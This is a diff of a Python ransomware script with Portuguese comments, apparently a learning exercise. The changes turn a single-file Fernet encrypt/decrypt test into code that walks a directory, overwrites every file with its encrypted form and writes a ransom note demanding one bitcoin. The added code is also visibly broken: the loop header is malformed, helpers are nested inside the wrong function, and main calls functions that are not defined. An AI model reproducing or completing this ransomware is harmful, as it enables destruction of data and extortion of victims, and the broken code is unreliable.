@@ -3,48 +3,37 @@
 #em seu interior, para executálo é necessario salvar e digitar no terminal ./ransoware.py
 
 from cryptography.fernet import Fernet
+import os
 
-# 1. Gerar e salvar uma chave
-def gerar_chave():
-    chave = Fernet.generate_key()
+#1. Gerar uma chave de criptografia e salvar
+def generate_key():
+    chave = Fernet.generate_key() 
+    with open("chave.key", "wb") as chave_file:
+        chave_file.write(chave)
 
-    with open("chave.key", "wb") as arquivo:
-        arquivo.write(chave)
+    #2. Carregar a chave salva
+    def carregar_chave():
+        return open("chave.key", "rb").read()
 
-    return chave
-
-
-# 2. Carregar a chave salva
-def carregar_chave():
-    with open("chave.key", "rb") as arquivo:
-        return arquivo.read()
-
-
-# 3. Criptografar um único arquivo de teste
-def criptografar_arquivo(arquivo, chave):
-    f = Fernet(chave)
-
-    with open(arquivo, "rb") as file:
-        dados = file.read()
-
-    dados_criptografados = f.encrypt(dados)
-
-    with open(arquivo + ".enc", "wb") as file:
-        file.write(dados_criptografados)
+    #3. Criptografar somente um arquivo
+    def criptografar_arquivo(arquivo, chave):
+        f = Fernet(chave)
+        with open(arquivo, "rb") as file:
+            dados = file.read()
+        dados_encriptados = f.encrypt(dados)
+        with open(arquivo, "wb") as file:
+            file.write(dados_encriptados)
 
 
-# 4. Descriptografar o arquivo de teste
-def descriptografar_arquivo(arquivo, chave):
-    f = Fernet(chave)
-
-    with open(arquivo, "rb") as file:
-        dados = file.read()
-
-    dados_originais = f.decrypt(dados)
-
-    with open("arquivo_recuperado.txt", "wb") as file:
-        file.write(dados_originais)
-
+#4. Encontrar arquivos para criptografar
+def encontrar_arquivos(diretorio):         
+    lista = []
+    for raiz, _,  in os.walk(diretorio):        
+        for nome in arquivos:
+            caminho = os.path.join(raiz, nome)
+            if nome != "ransoware.py" and not nome.endswith(".key"):
+                lista.append(caminho)
+    return lista
 
 
 #5. Mensagem de resgate
@@ -54,26 +43,31 @@ def criar_mensagem_resgate():
         f.write("Envia 1 bitcoin para o endereco e o comprovante!\n")
         f.write("Depois disso, enviaremos a chave para você recuperar seud dados.\n")
 
-
-# 6. Execução principal
+#6. Execução principal
 def main():
-    chave = gerar_chave()
+    gerar_chave()
+    chave = carregar_chave()
+    arquivos = encontrar_arquivos("test_files")
+    for arquivo in arquivos:
+        criptografar_arquivo(arquivo, chave)
+    mensagem_resgate()  
+    print("Ransomware executado! Os arquivos foram criptografados.")
 
-    criptografar_arquivo("teste.txt", chave)
-
-    chave_carregada = carregar_chave()
-
-    descriptografar_arquivo("teste.txt.enc", chave_carregada)
-
-    print("criptografia concluído!")
-    print("Arquivo original recuperado com sucesso.")
-
-
-# Iniciar o programa
-if __name__ == "__main__":
+if __name__ == "__main__":  
     main()
 
-       
+
+
+
+   
+
+   
+
+
+
+
+
+   
 
 
 
